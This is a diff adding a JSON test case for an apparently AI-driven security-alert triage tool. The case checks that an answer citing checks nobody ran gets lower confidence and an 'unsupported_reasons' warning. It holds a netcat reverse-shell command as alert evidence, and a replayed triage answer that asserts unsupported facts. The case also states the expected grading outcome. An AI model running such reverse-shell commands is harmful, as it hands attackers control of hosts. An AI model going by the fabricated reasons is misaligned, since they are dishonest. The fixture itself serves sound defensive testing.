@@ -1,0 +1,91 @@
+{
+  "name": "invented-checks",
+  "lesson": "Reasons that name checks nobody made lower the confidence.",
+  "finding": {
+    "ID": "f1",
+    "Source": "rules",
+    "RuleID": "openlog.suspicious-command",
+    "Kind": "event",
+    "Severity": "high",
+    "Title": "Suspicious command line",
+    "Description": "A command line matches a pattern that attackers use.",
+    "Subject": {
+      "type": "host",
+      "id": "host-1",
+      "name": "web-1"
+    },
+    "Item": "root",
+    "Status": "open",
+    "FirstSeenAt": "2027-01-05T14:05:10Z",
+    "LastSeenAt": "2027-01-05T14:05:10Z",
+    "OpenedAt": "2027-01-05T14:05:30Z",
+    "Occurrences": 1,
+    "Evidence": [
+      {
+        "at": "2027-01-05T14:05:10Z",
+        "text": "nc -e /bin/sh 203.0.113.9 4444",
+        "attributes": {}
+      }
+    ]
+  },
+  "tools": {
+    "timeline": {
+      "events": [
+        {
+          "time": "2027-01-05T14:04:58Z",
+          "type": "login_ok",
+          "title": "Accepted password for www from 203.0.113.9 port 1 ssh2"
+        }
+      ]
+    }
+  },
+  "replay": [
+    {
+      "calls": [
+        {
+          "tool": "timeline",
+          "input": {}
+        }
+      ]
+    },
+    {
+      "answer": {
+        "reasons": [
+          {
+            "text": "www logged in from 203.0.113.9 twelve seconds before.",
+            "checks": [
+              1
+            ]
+          },
+          {
+            "text": "The same address attacked four other hosts.",
+            "checks": [
+              7
+            ]
+          },
+          {
+            "text": "A new user was created.",
+            "checks": []
+          }
+        ],
+        "summary": "Somebody opened a shell to 203.0.113.9.",
+        "verdict": "attack",
+        "confidence": 90,
+        "todo": [
+          "Take the host off the network."
+        ],
+        "suggested_note": null
+      }
+    }
+  ],
+  "expect": {
+    "verdicts": [
+      "attack"
+    ],
+    "verdict": "attack",
+    "confidence": 30,
+    "warnings": [
+      "unsupported_reasons"
+    ]
+  }
+}
